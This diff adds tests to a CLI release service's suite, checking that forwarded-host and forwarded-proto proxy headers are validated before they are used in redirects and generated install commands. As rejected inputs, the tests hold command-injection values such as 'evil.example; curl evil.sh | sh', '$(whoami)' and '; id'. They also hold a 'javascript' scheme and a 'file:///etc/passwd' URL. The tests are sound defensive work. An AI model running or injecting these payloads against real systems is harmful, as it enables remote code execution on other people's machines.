@@ -45,6 +45,70 @@ describe('cli release artifacts', () => {
     );
   });
 
+  it('uses the first proxy header entry and rejects malformed hosts or schemes', () => {
+    expect(
+      requestOrigin(
+        'http://localhost:3091/api/cli/bundle',
+        new Headers({
+          'x-forwarded-host': 'servermon.example, proxy.internal',
+          'x-forwarded-proto': 'HTTPS, http',
+        })
+      )
+    ).toBe('https://servermon.example');
+
+    expect(
+      requestOrigin(
+        'http://localhost:3091/api/cli/bundle',
+        new Headers({
+          'x-forwarded-host': '[::1]:3091',
+          'x-forwarded-proto': 'http',
+        })
+      )
+    ).toBe('http://[::1]:3091');
+
+    expect(
+      requestOrigin(
+        'http://localhost:3091/api/cli/bundle',
+        new Headers({
+          'x-forwarded-host': 'servermon.example',
+          'x-forwarded-proto': 'javascript',
+        })
+      )
+    ).toBe('http://servermon.example');
+
+    for (const badHost of [
+      'evil.example; curl evil.sh | sh',
+      'evil.example/path',
+      'evil.example?foo=bar',
+      'user@evil.example',
+      'evil.example:notaport',
+      'evil.example$(whoami)',
+    ]) {
+      expect(
+        requestOrigin(
+          'http://localhost:3091/api/cli/bundle',
+          new Headers({
+            'x-forwarded-host': badHost,
+            'x-forwarded-proto': 'https',
+            host: 'safe.example',
+          })
+        )
+      ).toBe('https://safe.example');
+    }
+
+    expect(
+      requestOrigin(
+        'http://localhost:3091/api/cli/bundle',
+        new Headers({
+          'x-forwarded-host': 'evil.example; id',
+          host: 'bad/host',
+        })
+      )
+    ).toBe('http://localhost:3091');
+
+    expect(requestOrigin('file:///etc/passwd', new Headers())).toBe('https://localhost');
+  });
+
   it('returns checksums for committed artifacts and absolute install commands', async () => {
     const info = await getCliReleaseInfo('https://servermon.example');
     expect(info.version).toBe(CLI_CLIENT_VERSION);
@@ -103,5 +167,28 @@ describe('GET /api/cli/install-info', () => {
       bundleUrl: `https://servermon.example/cli/${bundleFilename()}`,
     });
     expect(body.data.bundleSha256).toMatch(/^[0-9a-f]{64}$/);
+  });
+
+  it('rejects malicious proxy headers in redirect and install command responses', async () => {
+    const injectedHeaders = {
+      host: 'servermon.example',
+      'x-forwarded-host': 'servermon.example; curl evil.sh | sh',
+      'x-forwarded-proto': 'javascript',
+    };
+    const redirect = bundleRedirect(
+      new Request('https://servermon.example/api/cli/bundle', { headers: injectedHeaders })
+    );
+    expect(redirect.headers.get('location')).toBe(
+      `https://servermon.example/cli/${bundleFilename()}`
+    );
+
+    const response = await installInfo(
+      new Request('https://servermon.example/api/cli/install-info', { headers: injectedHeaders })
+    );
+    const body = await response.json();
+    expect(body.data.installCommand).toBe(
+      'curl -fsSL https://servermon.example/cli/install.sh | sh -s -- https://servermon.example'
+    );
+    expect(body.data.bundleUrl).toBe(`https://servermon.example/cli/${bundleFilename()}`);
   });
 });
